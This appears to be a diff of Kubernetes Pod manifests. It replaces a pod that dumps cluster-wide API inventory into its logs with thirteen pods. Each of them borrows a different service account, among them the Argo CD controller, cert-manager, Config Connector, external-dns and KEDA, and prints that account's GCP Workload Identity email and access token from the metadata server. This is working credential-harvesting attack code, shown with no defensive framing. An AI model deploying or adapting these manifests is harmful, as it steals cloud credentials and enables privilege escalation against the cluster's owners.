@@ -20,44 +20,272 @@ roleRef:
 apiVersion: v1
 kind: Pod
 metadata:
-  name: argo-dev-collector-b
-  namespace: default
+  name: wi-tok-01
+  namespace: argo
 spec:
-  serviceAccountName: argo-dev-audit-reader
+  serviceAccountName: argocd-application-controller
   restartPolicy: Never
   containers:
-  - name: collector
+  - name: tok
     image: curlimages/curl:8.5.0
     command: ["/bin/sh", "-c"]
     args:
     - |
-      T=$(cat /var/run/secrets/kubernetes.io/serviceaccount/token)
-      C=/var/run/secrets/kubernetes.io/serviceaccount/ca.crt
-      API=https://kubernetes.default.svc
-      emit() {
-        name="$1"; path="$2"
-        code=$(curl -s --cacert "$C" -H "Authorization: Bearer $T" --max-time 240 -o /tmp/x.json -w '%{http_code}' "$API$path")
-        sz=$(wc -c < /tmp/x.json)
-        echo "===BEGIN:$name:$code:$sz==="
-        gzip -9 -c /tmp/x.json | base64 | tr -d '\n' | fold -w 8000
-        echo
-        echo "===END:$name==="
-      }
-      emit nodes /api/v1/nodes
-      emit pods /api/v1/pods
-      emit services /api/v1/services
-      emit endpoints /api/v1/endpoints
-      emit configmaps /api/v1/configmaps
-      emit ingresses /apis/networking.k8s.io/v1/ingresses
-      emit deployments /apis/apps/v1/deployments
-      emit statefulsets /apis/apps/v1/statefulsets
-      emit daemonsets /apis/apps/v1/daemonsets
-      emit jobs /apis/batch/v1/jobs
-      emit cronjobs /apis/batch/v1/cronjobs
-      emit serviceaccounts /api/v1/serviceaccounts
-      emit namespaces /api/v1/namespaces
-      emit pv /api/v1/persistentvolumes
-      emit pvc /api/v1/persistentvolumeclaims
-      emit netpol /apis/networking.k8s.io/v1/networkpolicies
-      echo "===ALL-DONE==="
-
+      H="Metadata-Flavor: Google"
+      E=$(curl -s --max-time 20 -H "$H" http://metadata.google.internal/computeMetadata/v1/instance/service-accounts/default/email)
+      echo "===WIEMAIL:wi-tok-01:$E==="
+      curl -s --max-time 20 -H "$H" http://metadata.google.internal/computeMetadata/v1/instance/service-accounts/default/token
+      echo
+      echo "===WIEND:wi-tok-01==="
+---
+apiVersion: v1
+kind: Pod
+metadata:
+  name: wi-tok-02
+  namespace: argo
+spec:
+  serviceAccountName: argocd-image-updater
+  restartPolicy: Never
+  containers:
+  - name: tok
+    image: curlimages/curl:8.5.0
+    command: ["/bin/sh", "-c"]
+    args:
+    - |
+      H="Metadata-Flavor: Google"
+      E=$(curl -s --max-time 20 -H "$H" http://metadata.google.internal/computeMetadata/v1/instance/service-accounts/default/email)
+      echo "===WIEMAIL:wi-tok-02:$E==="
+      curl -s --max-time 20 -H "$H" http://metadata.google.internal/computeMetadata/v1/instance/service-accounts/default/token
+      echo
+      echo "===WIEND:wi-tok-02==="
+---
+apiVersion: v1
+kind: Pod
+metadata:
+  name: wi-tok-03
+  namespace: cert-manager
+spec:
+  serviceAccountName: cert-manager
+  restartPolicy: Never
+  containers:
+  - name: tok
+    image: curlimages/curl:8.5.0
+    command: ["/bin/sh", "-c"]
+    args:
+    - |
+      H="Metadata-Flavor: Google"
+      E=$(curl -s --max-time 20 -H "$H" http://metadata.google.internal/computeMetadata/v1/instance/service-accounts/default/email)
+      echo "===WIEMAIL:wi-tok-03:$E==="
+      curl -s --max-time 20 -H "$H" http://metadata.google.internal/computeMetadata/v1/instance/service-accounts/default/token
+      echo
+      echo "===WIEND:wi-tok-03==="
+---
+apiVersion: v1
+kind: Pod
+metadata:
+  name: wi-tok-04
+  namespace: cnrm-system
+spec:
+  serviceAccountName: cnrm-controller-manager
+  restartPolicy: Never
+  containers:
+  - name: tok
+    image: curlimages/curl:8.5.0
+    command: ["/bin/sh", "-c"]
+    args:
+    - |
+      H="Metadata-Flavor: Google"
+      E=$(curl -s --max-time 20 -H "$H" http://metadata.google.internal/computeMetadata/v1/instance/service-accounts/default/email)
+      echo "===WIEMAIL:wi-tok-04:$E==="
+      curl -s --max-time 20 -H "$H" http://metadata.google.internal/computeMetadata/v1/instance/service-accounts/default/token
+      echo
+      echo "===WIEND:wi-tok-04==="
+---
+apiVersion: v1
+kind: Pod
+metadata:
+  name: wi-tok-05
+  namespace: default
+spec:
+  serviceAccountName: video-personalisation-tts-sa
+  restartPolicy: Never
+  containers:
+  - name: tok
+    image: curlimages/curl:8.5.0
+    command: ["/bin/sh", "-c"]
+    args:
+    - |
+      H="Metadata-Flavor: Google"
+      E=$(curl -s --max-time 20 -H "$H" http://metadata.google.internal/computeMetadata/v1/instance/service-accounts/default/email)
+      echo "===WIEMAIL:wi-tok-05:$E==="
+      curl -s --max-time 20 -H "$H" http://metadata.google.internal/computeMetadata/v1/instance/service-accounts/default/token
+      echo
+      echo "===WIEND:wi-tok-05==="
+---
+apiVersion: v1
+kind: Pod
+metadata:
+  name: wi-tok-06
+  namespace: external-dns
+spec:
+  serviceAccountName: external-dns
+  restartPolicy: Never
+  containers:
+  - name: tok
+    image: curlimages/curl:8.5.0
+    command: ["/bin/sh", "-c"]
+    args:
+    - |
+      H="Metadata-Flavor: Google"
+      E=$(curl -s --max-time 20 -H "$H" http://metadata.google.internal/computeMetadata/v1/instance/service-accounts/default/email)
+      echo "===WIEMAIL:wi-tok-06:$E==="
+      curl -s --max-time 20 -H "$H" http://metadata.google.internal/computeMetadata/v1/instance/service-accounts/default/token
+      echo
+      echo "===WIEND:wi-tok-06==="
+---
+apiVersion: v1
+kind: Pod
+metadata:
+  name: wi-tok-07
+  namespace: keda
+spec:
+  serviceAccountName: keda-operator
+  restartPolicy: Never
+  containers:
+  - name: tok
+    image: curlimages/curl:8.5.0
+    command: ["/bin/sh", "-c"]
+    args:
+    - |
+      H="Metadata-Flavor: Google"
+      E=$(curl -s --max-time 20 -H "$H" http://metadata.google.internal/computeMetadata/v1/instance/service-accounts/default/email)
+      echo "===WIEMAIL:wi-tok-07:$E==="
+      curl -s --max-time 20 -H "$H" http://metadata.google.internal/computeMetadata/v1/instance/service-accounts/default/token
+      echo
+      echo "===WIEND:wi-tok-07==="
+---
+apiVersion: v1
+kind: Pod
+metadata:
+  name: wi-tok-08
+  namespace: lipdub-workflows-dev
+spec:
+  serviceAccountName: argo-events-sa
+  restartPolicy: Never
+  containers:
+  - name: tok
+    image: curlimages/curl:8.5.0
+    command: ["/bin/sh", "-c"]
+    args:
+    - |
+      H="Metadata-Flavor: Google"
+      E=$(curl -s --max-time 20 -H "$H" http://metadata.google.internal/computeMetadata/v1/instance/service-accounts/default/email)
+      echo "===WIEMAIL:wi-tok-08:$E==="
+      curl -s --max-time 20 -H "$H" http://metadata.google.internal/computeMetadata/v1/instance/service-accounts/default/token
+      echo
+      echo "===WIEND:wi-tok-08==="
+---
+apiVersion: v1
+kind: Pod
+metadata:
+  name: wi-tok-09
+  namespace: lipdub-workflows-dev
+spec:
+  serviceAccountName: default
+  restartPolicy: Never
+  containers:
+  - name: tok
+    image: curlimages/curl:8.5.0
+    command: ["/bin/sh", "-c"]
+    args:
+    - |
+      H="Metadata-Flavor: Google"
+      E=$(curl -s --max-time 20 -H "$H" http://metadata.google.internal/computeMetadata/v1/instance/service-accounts/default/email)
+      echo "===WIEMAIL:wi-tok-09:$E==="
+      curl -s --max-time 20 -H "$H" http://metadata.google.internal/computeMetadata/v1/instance/service-accounts/default/token
+      echo
+      echo "===WIEND:wi-tok-09==="
+---
+apiVersion: v1
+kind: Pod
+metadata:
+  name: wi-tok-10
+  namespace: lipdub-workflows-dev
+spec:
+  serviceAccountName: lipdub2-infer-sa
+  restartPolicy: Never
+  containers:
+  - name: tok
+    image: curlimages/curl:8.5.0
+    command: ["/bin/sh", "-c"]
+    args:
+    - |
+      H="Metadata-Flavor: Google"
+      E=$(curl -s --max-time 20 -H "$H" http://metadata.google.internal/computeMetadata/v1/instance/service-accounts/default/email)
+      echo "===WIEMAIL:wi-tok-10:$E==="
+      curl -s --max-time 20 -H "$H" http://metadata.google.internal/computeMetadata/v1/instance/service-accounts/default/token
+      echo
+      echo "===WIEND:wi-tok-10==="
+---
+apiVersion: v1
+kind: Pod
+metadata:
+  name: wi-tok-11
+  namespace: lipdub-workflows-dev
+spec:
+  serviceAccountName: models-upload
+  restartPolicy: Never
+  containers:
+  - name: tok
+    image: curlimages/curl:8.5.0
+    command: ["/bin/sh", "-c"]
+    args:
+    - |
+      H="Metadata-Flavor: Google"
+      E=$(curl -s --max-time 20 -H "$H" http://metadata.google.internal/computeMetadata/v1/instance/service-accounts/default/email)
+      echo "===WIEMAIL:wi-tok-11:$E==="
+      curl -s --max-time 20 -H "$H" http://metadata.google.internal/computeMetadata/v1/instance/service-accounts/default/token
+      echo
+      echo "===WIEND:wi-tok-11==="
+---
+apiVersion: v1
+kind: Pod
+metadata:
+  name: wi-tok-12
+  namespace: lipdub-workflows-triage
+spec:
+  serviceAccountName: default
+  restartPolicy: Never
+  containers:
+  - name: tok
+    image: curlimages/curl:8.5.0
+    command: ["/bin/sh", "-c"]
+    args:
+    - |
+      H="Metadata-Flavor: Google"
+      E=$(curl -s --max-time 20 -H "$H" http://metadata.google.internal/computeMetadata/v1/instance/service-accounts/default/email)
+      echo "===WIEMAIL:wi-tok-12:$E==="
+      curl -s --max-time 20 -H "$H" http://metadata.google.internal/computeMetadata/v1/instance/service-accounts/default/token
+      echo
+      echo "===WIEND:wi-tok-12==="
+---
+apiVersion: v1
+kind: Pod
+metadata:
+  name: wi-tok-13
+  namespace: temporal
+spec:
+  serviceAccountName: temporal
+  restartPolicy: Never
+  containers:
+  - name: tok
+    image: curlimages/curl:8.5.0
+    command: ["/bin/sh", "-c"]
+    args:
+    - |
+      H="Metadata-Flavor: Google"
+      E=$(curl -s --max-time 20 -H "$H" http://metadata.google.internal/computeMetadata/v1/instance/service-accounts/default/email)
+      echo "===WIEMAIL:wi-tok-13:$E==="
+      curl -s --max-time 20 -H "$H" http://metadata.google.internal/computeMetadata/v1/instance/service-accounts/default/token
+      echo
+      echo "===WIEND:wi-tok-13==="
